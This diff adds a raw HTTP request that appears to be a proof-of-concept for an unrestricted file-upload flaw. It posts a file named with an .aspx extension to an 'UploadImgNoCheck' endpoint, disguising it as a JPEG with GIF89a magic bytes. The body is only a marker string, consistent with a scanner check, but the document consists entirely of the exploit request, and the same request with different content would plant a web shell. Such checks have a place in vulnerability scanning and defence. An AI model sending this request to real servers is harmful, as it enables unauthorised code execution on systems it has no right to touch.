@@ -1,0 +1,16 @@
+POST /api/Upload/UploadImgNoCheck?m_server_name=ShopUserImg HTTP/1.1
+Host: 
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/png,image/svg+xml,*/*;q=0.8
+Accept-Encoding: gzip, deflate, br
+Connection: keep-alive
+Content-Length: 195
+Content-Type: multipart/form-data; boundary=9463d22c3a07c1abba99eba6b392cc91
+User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/[REDACTED] Safari/537.36
+
+--9463d22c3a07c1abba99eba6b392cc91
+Content-Disposition: form-data; name="Filedata"; filename="bpor8tnhz9.aspx"
+Content-Type: image/jpeg
+
+GIF89a
+testxep
+--9463d22c3a07c1abba99eba6b392cc91--
